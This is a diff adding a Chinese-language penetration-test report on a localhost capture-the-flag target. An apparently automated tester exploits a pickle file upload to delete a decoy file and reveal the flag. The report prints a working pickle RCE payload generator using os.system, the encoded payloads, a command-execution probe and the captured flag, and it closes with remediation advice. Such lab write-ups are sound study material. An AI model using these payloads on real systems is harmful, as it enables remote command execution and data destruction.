@@ -1,0 +1,111 @@
+# Pickle 反序列化 RCE 渗透测试报告
+
+## 1. 概述
+
+### 1.1 测试目标
+对目标地址 `http://127.0.0.1:32840/` 进行渗透测试，验证其是否存在因 Pickle 文件上传未过滤导致的不安全反序列化远程代码执行（RCE）漏洞，并尝试获取 Flag。
+
+### 1.2 测试结论
+- **漏洞确认**: 目标存在 Critical 级不安全反序列化漏洞。
+- **Flag 获取**: 成功提取 Flag `flag{f96e0e03-a965-4c0d-a9dd-dccb9dfcb22c}`。
+- **利用链路**: 通过 `POST /` 接口上传恶意 Pickle 文件 -> 服务端反序列化触发 `os.system` -> 删除 `decoy.txt` -> 业务逻辑回显真实 Flag。
+
+---
+
+## 2. 侦察与接口分析
+
+### 2.1 页面结构分析
+对根路径 `GET /` 的请求返回 HTTP 200，响应体为 HTML 页面。关键发现如下：
+
+- **上传表单**: 页面包含一个文件上传表单，`action="/"`，`method="post"`，`enctype="multipart/form-data"`。
+- **文件字段**: 文件输入框 `name="pickle_file"`，表明后端期望接收 Pickle 格式文件。
+- **后端逻辑泄露**: 页面源码中 `<pre>` 标签展示了后端读取 Flag 的逻辑：
+  ```python
+  if os.path.exists('decoy.txt'):
+      flag = open('decoy.txt').read()
+  else:
+      flag = open('flag.txt').read()
+  ```
+- **当前状态**: 页面显示 "The current flag is: this is just the decoy"，说明 `decoy.txt` 存在且被优先读取。
+- **服务端指纹**: Server 头标识为 `uvicorn`。
+
+### 2.2 攻击面评估
+上传接口直接将用户提交的文件内容进行反序列化处理，且无任何格式校验或沙箱隔离。结合页面泄露的条件判断逻辑，攻击者可通过 RCE 删除 `decoy.txt` 文件，迫使服务端读取并回显真实的 `flag.txt` 内容。
+
+---
+
+## 3. 漏洞利用过程
+
+### 3.1 恶意载荷构造
+基于 Python pickle 协议 v4，构造包含 `__reduce__` 方法的恶意类，使反序列化时执行系统命令。
+
+**Payload 生成代码逻辑**:
+```python
+import pickle, os
+class RCE:
+    def __reduce__(self):
+        return (os.system, ('rm -f decoy.txt',))
+payload = pickle.dumps(RCE())
+```
+
+**生成的 Payload (Base64)**:
+```
+gASVKgAAAAAAAACMBXBvc2l4lIwGc3lzdGVtlJOUjA9ybSAtZiBkZWNveS50eHSUhZRSlC4=
+```
+
+**本地验证**: 在本地沙箱执行 `pickle.loads(payload)` 后，确认 `/tmp/pickle_rce_verified` 标记文件被创建，证明载荷语法正确且可触发命令执行。
+
+### 3.2 远程漏洞验证
+#### 3.2.1 初次探测
+向 `POST /` 发送执行 `id > /tmp/rce_output.txt` 的 Pickle 载荷。服务端返回 HTTP 200，但页面内容仍为 decoy，且无直接命令回显。这表明反序列化可能已触发但输出未反映在响应中，或命令执行环境受限。
+
+#### 3.2.2 业务逻辑绕过
+调整策略，发送执行 `rm -f decoy.txt` 的 Pickle 载荷。请求详情：
+- **URL**: `http://127.0.0.1:32840/`
+- **Method**: POST
+- **Content-Type**: multipart/form-data
+- **Field**: pickle_file (二进制 Pickle 流)
+
+**响应结果**:
+- **Status**: 200 OK
+- **Body 关键片段**: `<h5>The current flag is: flag{f96e0e03-a965-4c0d-a9dd-dccb9dfcb22c} </h5>`
+
+服务端成功反序列化恶意载荷，执行了删除命令，随后业务逻辑因 `decoy.txt` 不存在而读取 `flag.txt` 并将内容渲染至页面。
+
+---
+
+## 4. 证据汇总
+
+### 4.1 漏洞信息
+| 项目 | 内容 |
+| :--- | :--- |
+| 目标地址 | http://127.0.0.1:32840/ |
+| 漏洞类型 | 不安全反序列化 (Insecure Deserialization) |
+| 风险等级 | Critical / High |
+| 触发参数 | pickle_file |
+| 影响 | 远程代码执行 (RCE)，服务器完全失陷 |
+
+### 4.2 关键证据
+- **Flag**: `flag{f96e0e03-a965-4c0d-a9dd-dccb9dfcb22c}`
+- **恶意 Payload (Hex)**: `8004952a000000000000008c05706f736978948c0673797374656d9493948c0f726d202d66206465636f792e74787494859452942e`
+- **风险记录**: 已通过 `cybersecurity-risk` 工具归档至系统风险库。
+
+---
+
+## 5. 修复建议
+
+1.  **禁止反序列化不可信数据**: 永远不要对用户上传的文件或外部输入直接调用 `pickle.loads()`。
+2.  **使用安全替代方案**: 如需序列化传输，改用 JSON、XML 等纯数据格式；如必须使用 Pickle，应实施严格的来源验证与完整性校验。
+3.  **输入校验**: 对上传文件进行扩展名、MIME 类型及内容魔数的多重校验。
+4.  **最小权限原则**: 运行 Web 服务的进程应限制文件系统访问权限，避免以 root 身份运行。
+5.  **移除调试信息**: 生产环境中不应在页面上展示后端源代码或内部逻辑。
+
+---
+
+## 6. 附录
+
+### 6.1 参考文件
+- 根路径分析摘要: `task_1_1_1_root_page_analysis_result_summary.txt`
+- Payload 构建记录: `task_1_2_pickle_payload_build_result_summary.txt`
+- RCE 验证记录: `task_1_3_1_rce_primitive_check_result_summary.txt`
+- 风险输出记录: `task_1_4_risk_summary_output_result_summary.txt`
